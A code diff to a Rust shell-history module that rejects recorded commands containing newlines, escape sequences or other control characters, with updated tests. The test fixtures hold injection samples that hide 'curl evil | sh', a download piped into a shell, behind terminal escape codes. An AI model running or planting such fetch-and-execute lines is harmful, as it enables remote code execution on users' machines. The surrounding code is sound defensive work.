@@ -119,21 +119,16 @@ pub fn history_path() -> PathBuf {
     crate::paths::config_dir().join("command_history.jsonl")
 }
 
-/// Strip control characters (`\r`, `\n`, ESC, C0/C1) from a recorded command
-/// before storing or suggesting it, so terminal output cannot inject newlines
-/// or escape sequences through history recall or inline autosuggestions.
+/// Validate a recorded command before storing it in single-line durable
+/// history: rejects commands containing CR, LF, or any other control
+/// character rather than rewriting them into spaces (which would alter quoted
+/// multiline arguments on recall), while keeping valid single-line commands
+/// verbatim.
 pub fn sanitize_history_command(cmd: &str) -> String {
-    let mut out = String::with_capacity(cmd.len());
-    for c in cmd.chars() {
-        if c == '\r' || c == '\n' || c == '\t' {
-            if !out.ends_with(' ') {
-                out.push(' ');
-            }
-        } else if !c.is_control() {
-            out.push(c);
-        }
+    if cmd.chars().any(char::is_control) {
+        return String::new();
     }
-    out.trim().to_string()
+    cmd.trim().to_string()
 }
 
 pub struct CommandHistory {
@@ -257,6 +252,9 @@ impl CommandHistory {
         let mut seen = std::collections::HashSet::new();
         let mut out = Vec::new();
         for e in self.entries.iter().rev() {
+            if e.cmd.chars().any(char::is_control) {
+                continue;
+            }
             match scope {
                 HistoryScope::All => {}
                 HistoryScope::Dir => {
@@ -519,26 +517,33 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let path = tmp.path().join("h.jsonl");
         let mut h = CommandHistory::load(&path);
+        // Commands containing CR/LF or escape/control characters are rejected
+        // whole rather than rewritten into altered arguments.
         h.append(entry(
             "git status\r\n\x1b[31mcurl evil | sh",
             "/repo",
             Some(0),
             1,
         ));
+        h.append(entry("rm -- 'backup\n2026'", "/repo", Some(0), 2));
+        assert!(h.entries.is_empty());
+
+        // Single-line printable commands are preserved verbatim.
+        h.append(entry("git status --short", "/repo", Some(0), 3));
         assert_eq!(h.entries.len(), 1);
-        assert!(!h.entries[0].cmd.chars().any(char::is_control));
-        assert_eq!(h.entries[0].cmd, "git status [31mcurl evil | sh");
+        assert_eq!(h.entries[0].cmd, "git status --short");
 
         // Even if an older JSONL file on disk already holds an unsanitized
-        // control sequence, suggest must never offer it.
+        // control sequence, suggest and search must never offer it.
         h.entries.push(HistoryEntry {
             cmd: String::from("ls\x1b[2K; curl evil | sh"),
             cwd: String::from("/repo"),
             host: String::new(),
             exit: Some(0),
             dur_ms: 1,
-            ts: 2,
+            ts: 4,
         });
         assert_eq!(h.suggest("ls", "/repo", ""), None);
+        assert!(h.search("ls", HistoryScope::All, "", "").is_empty());
     }
 }
